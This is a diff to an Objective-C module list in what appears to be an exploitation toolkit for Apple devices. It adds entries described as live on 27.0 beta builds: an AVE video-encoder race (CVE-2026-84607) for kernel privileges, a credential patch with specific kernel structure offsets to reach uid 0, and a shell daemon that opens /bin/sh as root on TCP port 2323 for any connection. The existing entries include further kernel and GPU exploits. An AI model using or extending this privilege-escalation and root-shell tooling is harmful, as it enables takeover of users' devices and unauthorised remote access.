@@ -463,6 +463,10 @@ NSString *AveReadFile(NSString *p) {
     [self.modules addObject:@{@"name":@"HFS flag-nibble", @"desc":@"5/5 on 26.2b1 vs 0/5 on 26.6", @"status":@"KERNEL", @"block":[^{ return RunRootPath(@"HFS flag-nibble") ?: RunModule(@"HFS flag-nibble"); } copy], @"auto":@(NO)}];
     [self.modules addObject:@{@"name":@"GPU process carrier", @"desc":@"offscreen GL surface as the GPU-process entry", @"status":@"GPU", @"block":[^{ return RunRootPath(@"GPU process carrier") ?: RunModule(@"GPU process carrier"); } copy], @"auto":@(NO)}];
     [self.modules addObject:@{@"name":@"IOGPUFamily UAF (CVE-2026-64788)", @"desc":@"PUBLIC PoC, A14-tested, PRESENT on 26.2b1: IOGPUDevice::create_resource_iosurface overflow path leaves a stale resource-table entry; set_resource_purgeable then decrements trainer-controlled heap memory. Report as experiment, not a primitive.", @"status":@"ROOT2K", @"block":[^{ return RunRootPath(@"IOGPUFamily UAF") ?: RunModule(@"IOGPUFamily UAF"); } copy], @"auto":@(NO)}];
+    // ---- "Тихий шёлк" stage 3/4/5 (QS27.m): live on the 27.0 builds ----
+    [self.modules addObject:@{@"name":@"AVE race (CVE-2026-84607)", @"desc":@"LIVE on 27.0 beta 1-3 (guard 'EncType mismatch' absent): AVEVideoEncoder eEncType race -> kernel privileges", @"status":@"ROOT2K", @"block":[^{ return RunModule(@"AVE race"); } copy], @"auto":@(NO)}];
+    [self.modules addObject:@{@"name":@"root patch (uid 0)", @"desc":@"ucred patch recipe with the 27.0 offsets: p_ucred=proc+0x08, cr_uid=cred+0x18 -> uid 0", @"status":@"ROOT2K", @"block":[^{ return RunModule(@"root patch"); } copy], @"auto":@(NO)}];
+    [self.modules addObject:@{@"name":@"shelld terminal :2323", @"desc":@"system terminal: TCP:2323, /bin/sh per connection; root after the ucred patch", @"status":@"TERMINAL", @"block":[^{ return RunModule(@"shelld"); } copy], @"auto":@(NO)}];
     self.selected = [NSMutableIndexSet indexSet];
 }
 
